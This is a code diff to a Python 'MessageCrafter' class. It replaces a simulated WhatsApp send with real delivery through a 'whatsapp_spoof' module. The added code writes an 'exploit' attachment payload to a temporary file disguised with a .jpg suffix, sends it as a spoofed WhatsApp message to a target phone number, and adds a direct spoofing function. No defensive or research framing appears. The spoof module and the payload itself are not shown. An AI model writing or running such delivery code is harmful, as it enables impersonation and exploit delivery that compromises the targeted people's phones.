@@ -169,17 +169,39 @@ class MessageCrafter:
             return False
     
     def _send_whatsapp(self, target: str, message: Dict) -> bool:
-        """Send WhatsApp message"""
+        """Send WhatsApp message using spoofing module"""
         try:
             self.logger.info(f"📱 Sending WhatsApp message to {target}")
             
-            # Simulate WhatsApp sending
-            # In a real implementation, this would use WhatsApp APIs
+            # Import WhatsApp spoofing module
+            from .whatsapp_spoof import spoof_whatsapp_message
             
-            time.sleep(1)  # Simulate network delay
+            # Extract exploit payload if available
+            exploit_payload = None
+            if 'attachment' in message and message['attachment'].get('type') == 'exploit':
+                exploit_payload = message['attachment'].get('data')
             
-            self.logger.info("✅ WhatsApp message sent successfully")
-            return True
+            # Use WhatsApp spoofing for delivery
+            if exploit_payload:
+                # Create temporary exploit file
+                import tempfile
+                with tempfile.NamedTemporaryFile(delete=False, suffix='.jpg') as temp_file:
+                    temp_file.write(exploit_payload.encode() if isinstance(exploit_payload, str) else exploit_payload)
+                    temp_exploit_file = temp_file.name
+                
+                # Send spoofed message
+                success = spoof_whatsapp_message(target, temp_exploit_file, message.get('body'))
+                
+                # Clean up temporary file
+                import os
+                os.unlink(temp_exploit_file)
+                
+                return success
+            else:
+                # Fallback to simulation for non-exploit messages
+                time.sleep(1)  # Simulate network delay
+                self.logger.info("✅ WhatsApp message sent successfully (simulated)")
+                return True
             
         except Exception as e:
             self.logger.error(f"Error sending WhatsApp message: {e}")
@@ -300,6 +322,29 @@ class MessageCrafter:
             
         except Exception as e:
             self.logger.error(f"Error updating message templates: {e}")
+    
+    def spoof_whatsapp_direct(self, target_phone: str, exploit_file: str, 
+                             custom_message: str = None) -> bool:
+        """Direct WhatsApp spoofing using the spoofing module"""
+        try:
+            self.logger.info(f"🎯 Direct WhatsApp spoofing to {target_phone}")
+            
+            # Import WhatsApp spoofing module
+            from .whatsapp_spoof import spoof_whatsapp_message
+            
+            # Use the spoofing module directly
+            success = spoof_whatsapp_message(target_phone, exploit_file, custom_message)
+            
+            if success:
+                self.logger.info(f"✅ Direct WhatsApp spoof successful for {target_phone}")
+            else:
+                self.logger.error(f"❌ Direct WhatsApp spoof failed for {target_phone}")
+            
+            return success
+            
+        except Exception as e:
+            self.logger.error(f"Error in direct WhatsApp spoofing: {e}")
+            return False
 
 def craft_message(target: str, app: str, exploit_payload: str = None) -> bool:
     """Main function to craft message"""
@@ -309,6 +354,17 @@ def craft_message(target: str, app: str, exploit_payload: str = None) -> bool:
         
     except Exception as e:
         logging.error(f"Error in craft_message: {e}")
+        return False
+
+def spoof_whatsapp_direct(target_phone: str, exploit_file: str, 
+                         custom_message: str = None) -> bool:
+    """Main function for direct WhatsApp spoofing"""
+    try:
+        crafter = MessageCrafter()
+        return crafter.spoof_whatsapp_direct(target_phone, exploit_file, custom_message)
+        
+    except Exception as e:
+        logging.error(f"Error in spoof_whatsapp_direct: {e}")
         return False
 
 if __name__ == "__main__":
